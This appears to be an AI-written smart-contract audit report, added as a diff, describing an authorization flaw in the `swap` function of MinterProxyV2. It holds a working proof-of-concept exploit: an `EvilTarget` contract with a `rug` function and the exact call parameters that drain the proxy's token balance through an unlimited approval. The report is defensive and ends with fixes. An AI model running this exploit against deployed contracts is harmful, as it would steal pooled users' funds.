@@ -1,0 +1,82 @@
+I analyzed the contract in its bridge/minter context:
+
+- `vaultIn`, `vaultInAndCall`, `mintTo` are privileged mint/release paths and are restricted by `onlyController`.
+- Admin setters and emergency methods are `onlyOwner`.
+- User-facing paths are `vaultOut` and `swap`.
+
+The main **access-control/authorization flaw** is in `swap`, where an unprivileged user can make the contract approve an arbitrary target and execute arbitrary calldata, enabling unauthorized spending of contract-held tokens.
+
+---
+
+### 1) `swap` — unauthorized access to contract token balances via arbitrary approval+call  
+**Function:** `swap(...)`  
+**Location:** `contracts/MinterProxyV2.sol` (function block around the `swap` definition; same in `MainContractFlattened.sol`)  
+**Issue type:** Missing authorization/target restriction on sensitive token spending path
+
+#### Why this is an access control issue
+`swap` is public (intentionally), but it performs privileged-like actions on contract assets:
+
+- Transfers user tokens in.
+- If allowance to `target` is low, sets:
+  ```solidity
+  IERC20(tokenAddr).safeApprove(target, MAX_UINT256);
+  ```
+- Executes arbitrary external call:
+  ```solidity
+  target.functionCall(callData, ...)
+  ```
+
+There is **no whitelist or authorization check** on `target`/`callData`.  
+So any user can choose a malicious `target` and use that unlimited allowance to pull **all** `tokenAddr` held by this contract (not just the user’s deposit), i.e. pooled liquidity/fees/accidentally sent funds.
+
+This is unauthorized asset access by arbitrary callers.
+
+---
+
+## Proof of Concept (PoC)
+
+### Setup
+- Assume proxy currently holds `USDT` balance (e.g., bridge liquidity/fees): `1,000,000 USDT`.
+- Attacker has `1 USDT`.
+- Attacker deploys malicious target contract.
+
+### Malicious target
+```solidity
+contract EvilTarget {
+    function rug(address token, address proxy, address attacker, uint256 amt) external {
+        IERC20(token).transferFrom(proxy, attacker, amt); // spends proxy funds via allowance
+        payable(proxy).transfer(1); // send tiny native coin so swap balance check passes
+    }
+
+    receive() external payable {}
+}
+```
+
+### Attack call
+Attacker calls `MinterProxyV2.swap` with:
+- `tokenAddr = USDT`
+- `amount = 1` (attacker-approved/deposited)
+- `target = EvilTarget`
+- `receiveToken = NATIVE`
+- `receiver = attacker`
+- `minAmount = 1`
+- `callData = abi.encodeWithSelector(EvilTarget.rug.selector, USDT, proxy, attacker, 1_000_000e6)`
+- `order = non-empty bytes`
+
+### Result
+- Proxy grants `EvilTarget` max USDT allowance.
+- `EvilTarget` pulls huge USDT from proxy to attacker.
+- Sends 1 wei native back to proxy; output checks pass.
+- `swap` completes successfully and attacker keeps stolen USDT.
+
+---
+
+## Recommendation
+- Restrict `target` to a vetted whitelist (owner/controller managed), or
+- Use exact-amount allowance pattern (`approve(0)` then `approve(amount)`, then reset), and
+- Enforce post-call invariant that only intended `amount` can be spent (or strict balance-delta accounting for input token),
+- Consider isolating user swap funds from custody/liquidity balances.
+
+---
+
+If you want, I can also provide a hardened `swap` patch snippet.
